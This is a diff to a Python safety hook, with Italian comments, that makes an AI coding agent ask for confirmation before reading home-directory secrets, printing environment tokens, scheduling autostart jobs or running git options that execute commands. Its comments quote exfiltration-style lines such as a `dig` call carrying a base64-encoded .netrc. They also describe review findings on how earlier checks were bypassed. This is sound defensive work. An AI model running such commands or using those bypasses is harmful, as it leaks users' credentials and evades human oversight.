@@ -3,8 +3,8 @@
 
 I deny in settings.json coprono i casi a stringa esatta (`rm -rf /`, force-push col flag subito
 dopo push). Questo hook copre cio' che il match di stringa non gestisce, compreso il push forzato
-in ogni posizione del flag (7/11/2026). Gira su Bash e Monitor; su Read e Grep guarda solo le
-chiavi private in ~/.ssh (sotto).
+in ogni posizione del flag (7/11/2026). Gira su Bash e Monitor; su Read e Grep guarda le chiavi
+private in ~/.ssh e, dal 4/12/2026, gli altri segreti della home (sotto).
 
 BLOCCO DURO (exit 2, stderr -> modello):
 - fork bomb, raw write su disco (`> /dev/...`, `dd of=/dev/...`, `mkfs.*`)
@@ -26,13 +26,25 @@ CHIEDE CONFERMA (permissionDecision:"ask", exit 0):
   e le guardie (auto-modifica, codice non firmato installato da solo), i git hook e i servizi di
   avvio automatico, i CLAUDE.md, incluso il caso `cd ~/.claude/hooks && > file` (target relativo
   dopo un cd) e il codice passato a cmd e powershell; per la config anche il codice python e node che la
-  scrive (open, shutil.copy, os.replace, write_text, writeFileSync, extractall: _scrive_config_inline, HK-7)
+  scrive (open, shutil.copy, os.replace, write_text, writeFileSync, extractall: _scrive_config_inline, HK-7).
+  Dal 4/12/2026 (revisione, rilievi 1 e 11) anche una copia dal contenuto ignoto (`cp stuff/conf* ~/.claude/`,
+  `cp -R src/ ~/.claude`) verso una cartella protetta, e il settings*.json di un progetto (`cp x .claude/settings.json`)
+- avvio automatico su macOS e Linux: crontab (non -l), launchctl load, bootstrap, submit o enable, at, batch,
+  systemctl enable, link o edit, systemd-run con un orario (4/12/2026, revisione, rilievo 10)
+- git che esegue il comando di un'opzione: --upload-pack di fetch, pull, clone e ls-remote, `clone -u`,
+  --receive-pack ed --exec di push (4/12/2026, revisione, rilievo 4)
 - creazione di un file di unlock (*-unlock-*) che sbloccherebbe l'auto-modifica
 - lettura di file segreti via shell (cat/head/xxd/base64/perl/ruby/nc/redirezione
   `< file`... su chiavi private, ~/.ssh, ~/.aws/credentials, .gnupg, *.pem, .env...),
-  anche indiretta: `find <segreto> | xargs cat`, `find -exec cat`, `while read`
+  anche indiretta: `find <segreto> | xargs cat`, `find -exec cat`, `while read`. Dal 4/12/2026 (revisione,
+  rilievi 8 e 14) anche dentro `$( )` (`printf %s "$(cat ~/.netrc)"`), le credenziali di rclone e gcloud, e
+  un lettore ricorsivo (grep -r, ack, rg o ag con --hidden) su una cartella che contiene un segreto (`grep -r x ~`)
+- un token dell'ambiente stampato a schermo: echo o printf di `$GH_TOKEN` e simili, `jq -n env` (rilievo 37)
 - Read di un file in ~/.ssh che non è config, known_hosts, authorized_keys o una chiave
-  pubblica: una chiave privata con un nome libero sfugge ai deny (1/11/2026)
+  pubblica: una chiave privata con un nome libero sfugge ai deny (1/11/2026). Dal 4/12/2026 (revisione,
+  rilievi 5, 14 e 36) Read e Grep guardano anche gli altri segreti della home (.netrc, la cronologia,
+  ~/.claude.json, rclone, gcloud), sul percorso risolto coi link; Grep anche su una cartella che ne contiene
+  uno (`~`, `~/.config`)
 - sed che esegue in shell, col comando `e` o col flag `e` di s/// (regola sed-e, 1/11/2026)
 - git push con la destinazione riscritta nello stesso comando: `-c remote.X.url=`, pushurl,
   insteadOf, `--config-env`, GIT_CONFIG_* (regola git-destinazione, 1/11/2026)
@@ -425,7 +437,9 @@ _SECRET_PATH_ALTRE = (
     r"(?<!\s)(?:credentials\.json|token_cache\.json)|"
     r"\.pypirc|secrets\.env|\.secrets/|"
     r"\.config/gh/hosts\.yml|\.npmrc|\.claude/data/credentials/|"
-    r"\.docker/config\.json|\.kube/config")
+    r"\.docker/config\.json|\.kube/config|"
+    # 4/12/2026 (revisione, rilievi 5 e 14): le credenziali di rclone e di gcloud.
+    r"rclone\.conf(?![\w.-])|\.config/gcloud/")
 # Le alternative `testa[^\s'"]*fine`: dalla testa la corsa arriva all'ultima fine della parola.
 _SECRET_PATH_CODE = (
     (r"(?<!\s)service-account", r"\.json"), (r"(?<!\s)client_secret", r"\.json"),
@@ -563,7 +577,7 @@ _SECRET_REDIR_RE = re.compile(
     r"token_cache\.json|client_secret|\.claude/data/credentials/|"
     # 21/11/2026 (#6259, S13): `dig "$(base64 < ~/.netrc).host"` porta fuori il file senza un lettore
     r"\.netrc(?![\w.-])|\.npmrc(?![\w.-])|\.kube/config(?![\w.-])|\.docker/config\.json|\.config/gh/hosts\.yml|"
-    r"\.(?:zsh|bash)_history|"
+    r"\.(?:zsh|bash)_history|rclone\.conf|"
     r"(?<![\w.])\.env\b(?!\.(?:example|sample|template|dist)\b))",
     re.IGNORECASE,
 )
@@ -736,7 +750,9 @@ _SEGRETI_CASA = re.compile(r"^(?:\.ssh(?:/.*)?|\.aws/(?!config$).+|\.gnupg(?:/.*
                            # 21/11/2026 (#6259, S6): la cronologia della shell e dei client tiene i token scritti
                            # a mano in un comando.
                            r"\.(?:zsh_history|zhistory|bash_history|sh_history|psql_history|mysql_history|"
-                           r"python_history|node_repl_history)|\.local/share/fish/fish_history)$")
+                           r"python_history|node_repl_history)|\.local/share/fish/fish_history|"
+                           # 4/12/2026 (revisione, rilievi 5 e 14): rclone e gcloud tengono token e chiavi.
+                           r"\.config/rclone/rclone\.conf|\.config/gcloud(?:/.*)?)$")
 _CRONOLOGIE = (".zsh_history", ".zhistory", ".bash_history", ".sh_history", ".psql_history", ".mysql_history",
                ".python_history", ".node_repl_history")
 _SSH_PUBBLICI = re.compile(r"^\.ssh(?:/(?:config|config\.d(?:/.*)?|known_hosts(?:\.old)?|authorized_keys|"
@@ -748,8 +764,9 @@ _INNOCUI_SEGRETI = frozenset("ls stat chmod chown chgrp mkdir rmdir touch test [
 _GLOB_CARATTERI = re.compile(r"[*?\[]")
 # Gli stessi segreti di _SEGRETI_CASA, come elenchi: un glob si confronta pezzo per pezzo con ognuno (#6279).
 _SEGRETI_CASA_FILE = (".netrc", ".git-credentials", ".pypirc", ".npmrc", ".claude.json", ".config/gh/hosts.yml",
-                      ".docker/config.json", ".kube/config", ".local/share/fish/fish_history") + _CRONOLOGIE
-_SEGRETI_CASA_CARTELLE = (".ssh", ".aws", ".gnupg", ".secrets", ".claude/data/credentials")
+                      ".docker/config.json", ".kube/config", ".local/share/fish/fish_history",
+                      ".config/rclone/rclone.conf") + _CRONOLOGIE
+_SEGRETI_CASA_CARTELLE = (".ssh", ".aws", ".gnupg", ".secrets", ".claude/data/credentials", ".config/gcloud")
 # `shopt -s dotglob` e `setopt globdots`: con queste `*` trova anche i nomi che cominciano col punto.
 _PUNTO_NEI_GLOB = re.compile(r"dotglob|glob_?dots", re.IGNORECASE)
 _GRAFFE_TETTO = 64
@@ -815,7 +832,7 @@ def _segreto_di_casa(p: str, cartella: bool = False, punto: bool = False) -> boo
         if not p.startswith(h + os.sep):
             return False
     rel = os.path.relpath(p, h).replace(os.sep, "/")
-    if cartella and rel in (".ssh", ".aws", ".gnupg", ".secrets", ".claude/data/credentials"):
+    if cartella and rel in _SEGRETI_CASA_CARTELLE:
         return True
     if not _GLOB_CARATTERI.search(rel):
         return "/" in rel or rel in (".netrc", ".git-credentials", ".pypirc", ".npmrc", ".claude.json") + _CRONOLOGIE \
@@ -842,12 +859,50 @@ def _segreto_di_casa(p: str, cartella: bool = False, punto: bool = False) -> boo
     return False
 
 
-def _segreti_risolti(command: str, cwd: str) -> bool:
-    """True se un argomento di un programma fuori da _INNOCUI_SEGRETI cade fra i segreti della home."""
+def _antenato_di_segreti(p: str) -> bool:
+    """True se la cartella assoluta `p` contiene un segreto della home: la home, una cartella sopra (`/`,
+    `/Users`) o una cartella fra la home e un segreto (`~/.config`, `~/.config/gh`). Un lettore ricorsivo che
+    ci entra stampa anche il segreto (4/12/2026, revisione, rilievo 14)."""
+    p = os.path.normpath(p)
+    for h in dict.fromkeys((os.path.normpath(_home()), os.path.realpath(_home()))):
+        if p == h or h.startswith(p.rstrip(os.sep) + os.sep):
+            return True
+        if not p.startswith(h + os.sep):
+            continue
+        rel = os.path.relpath(p, h).replace(os.sep, "/") + "/"
+        if any(nome.startswith(rel) for nome in _SEGRETI_CASA_FILE + _SEGRETI_CASA_CARTELLE):
+            return True
+    return False
+
+
+def _ricorsivo_coi_nascosti(nome: str, args) -> bool:
+    """True se il programma legge le cartelle intere, file nascosti compresi: grep -r, ack, rg e ag con
+    `--hidden` o senza filtri (`-uu`, `-u`). Senza, rg e ag saltano i file col punto, cioè i segreti della
+    home. `rg --files` stampa solo i nomi."""
+    corte = "".join(a[1:] for a in args if a.startswith("-") and not a.startswith("--"))
+    if nome in ("grep", "egrep", "fgrep"):
+        return any(a in ("--recursive", "--dereference-recursive") for a in args) or "r" in corte or "R" in corte
+    if nome == "ack":
+        return True
+    if nome == "rg":
+        return "--files" not in args and ("--hidden" in args or "." in corte or corte.count("u") >= 2)
+    if nome == "ag":
+        return any(a in ("--hidden", "--unrestricted") for a in args) or "u" in corte
+    return False
+
+
+def _segreti_risolti(command: str, cwd: str, profondita: int = 0) -> bool:
+    """True se un argomento di un programma fuori da _INNOCUI_SEGRETI cade fra i segreti della home.
+    Dal 4/12/2026 (revisione, rilievo 8) anche dentro `$( )` e i backtick: `printf %s "$(cat ~/.netrc)"`."""
     try:
-        voci = _programmi_con_cd(_fc.testo_shell(command))
+        testo = _fc.testo_shell(command)
+        voci = _programmi_con_cd(testo)
     except Exception:
         return False
+    if profondita < 3:
+        for corpo in _cmd_subst_bodies(testo):
+            if corpo.strip() and _segreti_risolti(corpo, cwd, profondita + 1):
+                return True
     punto = bool(_PUNTO_NEI_GLOB.search(command))
     for nome, args, cds in voci:
         nome = _fc._nome(nome)
@@ -865,6 +920,26 @@ def _segreti_risolti(command: str, cwd: str) -> bool:
                 t in ("--recursive", "--dereference-recursive") or (t.startswith("-") and not t.startswith("--")
                                                                     and ("r" in t or "R" in t)) for t in args))
         basi = [b for b in _basi_dopo_cd(cds, cwd) if b] if cwd else []
+        # Un lettore ricorsivo su una cartella che contiene un segreto: `grep -r token ~`, `rg --hidden x
+        # ~/.config` (4/12/2026, revisione, rilievo 14). Contano le cartelle scritte, non quella del comando.
+        if _ricorsivo_coi_nascosti(nome, args):
+            cartelle = _senza_pattern(nome, args)
+            if nome in ("ag", "ack"):  # il primo argomento libero è il pattern
+                liberi = [x for x in cartelle if not x.startswith("-")]
+                cartelle = liberi[1:]
+            for a in dict.fromkeys(cartelle):
+                t = None if a.startswith("-") else _expand_vars(a)
+                if t is None:
+                    continue
+                t = os.path.expanduser(t)
+                for base in ([None] if os.path.isabs(t) else basi):
+                    q = os.path.normpath(t if base is None else os.path.join(base, t))
+                    try:
+                        vero = os.path.realpath(q)
+                    except OSError:
+                        vero = q
+                    if _antenato_di_segreti(q) or _antenato_di_segreti(vero):
+                        return True
         visti = set()  # una parola ripetuta ha lo stesso giudizio (LG05, #6453)
         j = 0
         while j < len(args):
@@ -1516,10 +1591,15 @@ def _rsync_remoto(cmd0, t):
     return cmd0 == "rsync" and bool(_RSYNC_REMOTO.match(t))
 
 
-def _dentro_la_cartella(cmd0, toks, base_cwd):
+def _dentro_la_cartella(cmd0, toks, base_cwd, ignote=None):
     """I percorsi `destinazione/nome-sorgente` che cp, mv, install, ln e rsync scrivono quando la
     destinazione è una cartella: finisce con `/`, esiste come cartella, arriva da -t, o le sorgenti
-    sono più di una. `ln` con un solo argomento crea il link nella cartella corrente."""
+    sono più di una. `ln` con un solo argomento crea il link nella cartella corrente.
+
+    In `ignote` (se c'è) finisce la cartella di destinazione quando i nomi che riceve non si leggono dal
+    comando: una sorgente con un glob nel nome (`stuff/conf*`), con una variabile, o copiata per contenuto
+    (`src/`, `src/.`, `.`). Quei nomi dipendono dal disco al momento della copia, e una sorgente può nascere
+    nello stesso comando (4/12/2026, revisione, rilievo 1)."""
     liberi, cartella, i = [], None, 1
     while i < len(toks):
         t = toks[i]
@@ -1548,6 +1628,10 @@ def _dentro_la_cartella(cmd0, toks, base_cwd):
         return []
     out = []
     for sorgente in sorgenti:
+        nome_scritto = os.path.basename(sorgente.rstrip("/\\"))
+        if ignote is not None and (sorgente in (".", "..") or sorgente.endswith(("/", "\\", "/.", "\\."))
+                                   or _GLOB_RE.search(nome_scritto) or "$" in nome_scritto or "`" in nome_scritto):
+            ignote.append(cartella)
         # `cp -R src/. dest/` e `rsync src/ dest/` copiano il contenuto: contano i nomi dentro la sorgente.
         if sorgente in (".", "..") or sorgente.endswith(("/.", "\\.")) or (
                 cmd0 == "rsync" and sorgente.endswith(("/", "\\"))):
@@ -1591,6 +1675,14 @@ def _risolti(target, cwd, link=None):
         if r and r != c:
             out.append(r)
     return out
+
+
+def _settings_di_progetto(p):
+    """True per il settings*.json nella cartella .claude di un progetto: permessi e hook di quel progetto."""
+    if not p:
+        return False
+    p = _piega(os.path.normpath(p))
+    return os.path.basename(os.path.dirname(p)) == ".claude" and fnmatch.fnmatchcase(os.path.basename(p), "settings*.json")
 
 
 def _contiene_protetti(p, sopra=True):
@@ -1704,6 +1796,19 @@ def _writes_config(command, cwd, protetto=None, sed=True, cancella=False, crea=F
             visti[(parola, base)] = any(protetto(q) for q in _risolti(parola, base, link))
         return visti[(parola, base)]
 
+    def scrive(parola, base):
+        """colpisce, e per la config anche il settings*.json di un progetto (`cp x .claude/settings.json`):
+        `>` e tee lì chiedevano già dal testo, cp, install e mv no (4/12/2026, revisione, rilievo 11). Una
+        cancellazione (`rm .claude/settings.local.json`) resta fuori: il progetto torna alle impostazioni
+        dell'utente."""
+        return colpisce(parola, base) or (larga and any(_settings_di_progetto(q) for q in _risolti(parola, base, link)))
+
+    def cartella_ignota(parola, base):
+        """True se una cartella che riceve nomi ignoti sta in un albero protetto o, per la config, contiene
+        o è sopra ~/.claude."""
+        return any(protetto(q) or protetto(os.path.join(q, "x")) or (larga and _contiene_protetti(q, True))
+                   for q in _risolti(parola, base, link))
+
     def cartella_colpita(parola, base, sopra=False):
         return any(protetto(q) or protetto(os.path.join(q, "x")) or _contiene_protetti(q, sopra)
                    for q in _risolti(parola, base, link))
@@ -1765,7 +1870,7 @@ def _writes_config(command, cwd, protetto=None, sed=True, cancella=False, crea=F
             if output and colpisce(output, base_cwd):
                 return True
         # redirezioni verso un file, anche fra virgolette
-        if any(colpisce(b, base_cwd) for b in _bersagli_redirezione(seg)):
+        if any(scrive(b, base_cwd) for b in _bersagli_redirezione(seg)):
             return True
         # binario di scrittura con un target come argomento. Le redirezioni escono dalle parole: in
         # `cp x ~/.claude/ 2>/dev/null` l'ultimo argomento è la cartella, non `2>/dev/null` (#5261).
@@ -1805,10 +1910,15 @@ def _writes_config(command, cwd, protetto=None, sed=True, cancella=False, crea=F
                 # "of=settings.json", e dopo un cd in ~/.claude passava.
                 argomenti = [t[3:] for t in toks[1:] if t.startswith("of=")]
             for t in argomenti:
-                if colpisce(t, base_cwd):
+                if scrive(t, base_cwd):
                     return True
         if cmd0 in _COPIANO:
-            if any(colpisce(t, base_cwd) for t in _dentro_la_cartella(cmd0, toks, base_cwd)):
+            ignote = []
+            if any(scrive(t, base_cwd) for t in _dentro_la_cartella(cmd0, toks, base_cwd, ignote)):
+                return True
+            # Nomi che non si leggono verso una cartella protetta: chiede senza guardare il disco, che può
+            # cambiare prima della copia (`cp -R src/ ~/.claude`, `cp stuff/conf* ~/.claude/`; rilievo 1).
+            if any(cartella_ignota(c, base_cwd) for c in dict.fromkeys(ignote)):
                 return True
         if crea and cmd0 == "mkdir":
             if any(colpisce(t, base_cwd) for t in toks[1:] if not t.startswith("-")):
@@ -3105,6 +3215,54 @@ def _avvio_windows(testo):
     return None
 
 
+def _avvio_unix(testo):
+    """Il motivo se il comando registra codice che parte da solo su macOS o Linux, None altrimenti
+    (4/12/2026, revisione, rilievo 10: crontab, launchctl, at e systemctl passavano, schtasks chiedeva)."""
+    for parola, args in _comandi_ovunque(testo):
+        nome = _fc._nome(parola).lower()
+        if nome == "crontab" and "-l" not in args:
+            return "crontab, che pianifica un comando a orario fisso"
+        if nome == "launchctl" and any(a in ("load", "bootstrap", "submit", "enable") for a in args):
+            return "launchctl, che registra un servizio di macOS"
+        if nome == "at" and not any(a in ("-l", "-r", "-d", "-c") for a in args):
+            return "at, che lancia un comando più tardi"
+        if nome == "batch":
+            return "batch, che lancia un comando più tardi"
+        if nome == "systemctl" and any(a in ("enable", "reenable", "link", "edit") for a in args):
+            return "systemctl, che registra un servizio di Linux"
+        if nome == "systemd-run" and any(a.startswith("--on-") for a in args):
+            return "systemd-run con un orario, un timer di Linux"
+    return None
+
+
+# I sottocomandi di git che lanciano il programma remoto scritto in un'opzione: `--upload-pack`, `--receive-pack`
+# ed `--exec` eseguono quel comando anche verso un remoto locale (4/12/2026, revisione, rilievo 4).
+_GIT_PROGRAMMA_REMOTO = {
+    "fetch": ("--upload-pack",), "pull": ("--upload-pack",), "clone": ("--upload-pack",),
+    "ls-remote": ("--upload-pack", "--exec"), "fetch-pack": ("--upload-pack", "--exec"),
+    "push": ("--receive-pack", "--exec"), "send-pack": ("--receive-pack", "--exec"), "archive": ("--exec",),
+}
+
+
+def _git_programma_remoto(testo):
+    """La forma se un git esegue il comando scritto in --upload-pack, --receive-pack, --exec o `clone -u`, None
+    altrimenti. `fetch -u` è --update-head-ok e `push -u` è --set-upstream: quelli non eseguono niente."""
+    for parola, args in _comandi_ovunque(testo):
+        if _fc._nome(parola) != "git":
+            continue
+        _c, sotto, resto = _git_parti(args)
+        lunghe = _GIT_PROGRAMMA_REMOTO.get(sotto)
+        if not lunghe:
+            continue
+        scritte = [a for a in resto if a.startswith("--")]
+        for lunga in lunghe:
+            if _lunga(scritte, lunga):
+                return f"git {sotto} {lunga}"
+        if sotto == "clone" and any(re.match(r"^-[lsqvn]*u", a) for a in resto):
+            return "git clone -u"
+    return None
+
+
 _PUSH_RISCRIVE = ("--force", "--force-with-lease", "--force-if-includes", "--mirror", "--delete", "--prune")
 
 
@@ -3937,6 +4095,53 @@ for _f in ("deno", "bun"):
 _STAMPANO = frozenset(("echo", "printf", "print"))
 
 
+# Una variabile col nome di un segreto: GH_TOKEN, OPENAI_API_KEY, BW_SESSION, DB_PASSWORD. `${#NOME}` è la lunghezza.
+_VAR_SEGRETA = re.compile(r"\$\{?([A-Za-z0-9_]*(?:TOKEN|KEY|SECRET|PASSWORD|PASSWD|SESSION))\b")
+# jq legge l'ambiente con `env` o `$ENV` nel filtro; `.env` è un campo del JSON.
+_JQ_AMBIENTE = re.compile(r"(?<![\w.$])env\b|\$ENV\b")
+
+
+# I programmi che ristampano il testo che ricevono, intero o trasformato in un modo che si inverte.
+_RISTAMPANO = frozenset("cat head tail tee tr rev fold base64 xxd od hexdump less more sort uniq".split())
+
+
+def _stampa_ambiente(testo):
+    """Cosa stampa, se un comando mostra il valore di un segreto dell'ambiente (4/12/2026, revisione, rilievo 37):
+    echo, printf o print con una variabile col nome di un token, senza redirezione verso un file, come ultimo
+    comando di una pipe o seguito solo da programmi che ristampano il testo (`| cat`, `| base64`); jq con `env`
+    o `$ENV` nel filtro. Un valore passato a un altro programma (`echo "$GH_TOKEN" | gh auth login
+    --with-token`) non arriva allo schermo."""
+    for pipe in re.split(r"(?:&&|\|\||;|\n)", testo):
+        stadi = [x for x in re.split(r"(?<!\|)\|(?!\|)", pipe) if x.strip()]
+        if not stadi:
+            continue
+        nomi = []
+        for stadio in stadi:
+            try:
+                primo = _fc.comandi(stadio)[:1]
+            except Exception:
+                primo = []
+            nomi.append(_fc._nome(primo[0][0]) if primo else "")
+        for posizione, stadio in enumerate(stadi):
+            a_schermo = all(n in _RISTAMPANO for n in nomi[posizione + 1:])
+            try:
+                comandi = _fc.comandi(stadio)
+            except Exception:
+                continue
+            for parola, args in comandi[:1]:
+                nome = _fc._nome(parola)
+                rediretto = any(a in (">", ">>", "&>") or (a[:1] in "0123456789" and a[1:] in (">", ">>"))
+                                for a in args) or re.search(r"(?<![0-9&])>", stadio)
+                if nome in _STAMPANO and a_schermo and not rediretto:
+                    m = _VAR_SEGRETA.search(" ".join(args))
+                    if m:
+                        return f"il valore di {m.group(1)}"
+                if nome == "jq" and not rediretto and any(_JQ_AMBIENTE.search(a) for a in args
+                                                          if not a.startswith("-")):
+                    return "le variabili dell'ambiente con jq"
+    return None
+
+
 def _segreti_visti(comandi):
     """Quanti percorsi dei segreti stanno negli argomenti di un programma visibile, che le regole sopra hanno
     già giudicato (`ssh -i ~/.ssh/id_x host`)."""
@@ -4087,6 +4292,25 @@ def _inert_reference(command: str) -> bool:
     return bool(re.match(r"\s*(?:echo|printf|cat)\b", command))
 
 
+def _percorsi_dello_strumento(percorso: str, data: dict) -> list:
+    """Il percorso di Read o Grep come lo apre lo strumento: `~` espansa, relativo alla cartella della
+    sessione, e col link risolto (4/12/2026, revisione, rilievi 5 e 36). Vuoto se non si risolve."""
+    if not percorso:
+        return []
+    try:
+        t = os.path.expanduser(percorso)
+        if not os.path.isabs(t):
+            base = data.get("cwd") or ""
+            if not base:
+                return []
+            t = os.path.join(base, t)
+        q = os.path.normpath(t)
+        vero = os.path.realpath(q)
+    except (OSError, ValueError, TypeError):
+        return []
+    return list(dict.fromkeys((q, vero)))
+
+
 def main() -> int:
     try:
         if hasattr(signal, "SIGALRM"):
@@ -4109,22 +4333,41 @@ def main() -> int:
 
     # Read di una chiave privata in ~/.ssh con un nome libero (`~/.ssh/github`): i deny di settings.json
     # coprono solo i nomi noti, e `Read` in allow salta il classificatore (1/11/2026, F01).
+    # Dal 4/12/2026 (revisione, rilievi 5 e 36) conta anche il percorso risolto (`~`, la cartella della
+    # sessione, i link) e ogni segreto della home: .netrc, la cronologia, ~/.claude.json, rclone, gcloud.
     if data.get("tool_name") == "Read":
         percorso = str((data.get("tool_input") or {}).get("file_path") or "")
-        if _SSH_LETTURA.search(re.sub(r"/+", "/", percorso.replace("\\", "/"))):
+        scritti = [re.sub(r"/+", "/", x.replace("\\", "/")) for x in [percorso] + _percorsi_dello_strumento(percorso, data)]
+        if any(_SSH_LETTURA.search(x) for x in scritti):
             return _ask("segreto",
                 "Lettura di un file in ~/.ssh che non è config, known_hosts, authorized_keys o una chiave "
                 "pubblica: è probabilmente una chiave privata, e il contenuto finirebbe nel contesto. "
                 "Conferma solo se serve davvero.")
+        if any(_segreto_di_casa(q) for q in _percorsi_dello_strumento(percorso, data)):
+            return _ask("segreto",
+                "Lettura di un file segreto della home (password, token, cronologia dei comandi, chiavi di un "
+                "servizio): il contenuto finirebbe nel contesto, e da lì può uscire verso altri. Conferma solo "
+                "se serve davvero.")
         return 0
     # Grep stampa le righe dei file che legge: su una chiave di ~/.ssh o sulla cartella intera vale come
     # Read (review del 7/11/2026, finding 4). settings.json gli manda anche il tool Grep.
+    # Dal 4/12/2026 (revisione, rilievo 14) anche su una cartella che contiene un segreto: `~`, `~/.config`.
+    # Senza `path` Grep cerca nella cartella della sessione: quella non conta, se no chi apre Claude Code nella
+    # home avrebbe una domanda a ogni ricerca.
     if data.get("tool_name") == "Grep":
-        percorso = re.sub(r"/+", "/", str((data.get("tool_input") or {}).get("path") or "").replace("\\", "/"))
-        if _SSH_LETTURA.search(percorso) or re.search(r"(?:^|/)\.ssh/?$", percorso):
+        grezzo = str((data.get("tool_input") or {}).get("path") or "")
+        percorso = re.sub(r"/+", "/", grezzo.replace("\\", "/"))
+        risolti = _percorsi_dello_strumento(grezzo, data) if grezzo else []
+        dritti = [percorso] + [re.sub(r"/+", "/", q.replace("\\", "/")) for q in risolti]
+        if any(_SSH_LETTURA.search(x) or re.search(r"(?:^|/)\.ssh/?$", x) for x in dritti if x):
             return _ask("segreto",
                 "Ricerca con Grep dentro ~/.ssh: le righe trovate delle chiavi private finirebbero nel "
                 "contesto. Conferma solo se serve davvero.")
+        if any(_segreto_di_casa(q, cartella=True) or _antenato_di_segreti(q) for q in risolti):
+            return _ask("segreto",
+                "Ricerca con Grep in una cartella che contiene un file segreto della home (password, token, "
+                "chiavi): le righe trovate finirebbero nel contesto. Cerca in una cartella più precisa, o "
+                "conferma solo se serve davvero.")
         return 0
     if data.get("tool_name") not in ("Bash", "Monitor"):  # Monitor lancia comandi shell (19/10/2026)
         return 0
@@ -4248,6 +4491,27 @@ def main() -> int:
             "accesso o a un orario, anche fuori da Claude Code. Conferma solo se l'hai chiesto tu."
         )
 
+    # Su macOS e Linux: crontab, launchctl, at, systemctl (4/12/2026, revisione, rilievo 10).
+    try:
+        avvio = _avvio_unix(testo)
+    except Exception:
+        avvio = None
+    if avvio:
+        return _ask("avvio-automatico",
+            f"Avvio automatico ({avvio}): il comando partirebbe da solo, a un orario o a ogni accesso, anche "
+            "fuori da Claude Code. Conferma solo se l'hai chiesto tu."
+        )
+    # git che esegue il comando di un'opzione: `git fetch --upload-pack='…'` (4/12/2026, revisione, rilievo 4).
+    try:
+        remoto = _git_programma_remoto(testo)
+    except Exception:
+        remoto = None
+    if remoto:
+        return _ask("avvio-automatico",
+            f"{remoto} esegue il comando scritto nell'opzione, anche verso un remoto locale: è codice che parte "
+            "da git, non uno scaricamento. Conferma solo se l'hai chiesto tu."
+        )
+
     # 2a-ter) git config su una chiave che esegue un comando -> ask (21/11/2026, #6259, S4)
     try:
         chiave = _git_config_comando(testo)
@@ -4308,6 +4572,17 @@ def main() -> int:
             "Il comando legge un file segreto (una chiave privata, una password, "
             "~/.ssh, ~/.aws...). Il contenuto finisce nella conversazione, e da lì può "
             "uscire verso altri. Conferma solo se serve davvero."
+        )
+    # 4/12/2026 (revisione, rilievo 37): un token dell'ambiente stampato a schermo (`printf %s "$GH_TOKEN"`,
+    # `jq -n env`) finisce nella conversazione come un file segreto letto.
+    try:
+        stampa = _stampa_ambiente(testo)
+    except Exception:
+        stampa = None
+    if stampa:
+        return _ask("segreto",
+            f"Il comando stampa {stampa}: il valore finisce nella conversazione, e da lì può uscire verso altri. "
+            "Per sapere se c'è, usa la lunghezza (`${#NOME}`). Conferma solo se serve davvero."
         )
 
     # 3-bis) sed che scrive col comando `w` -> ask
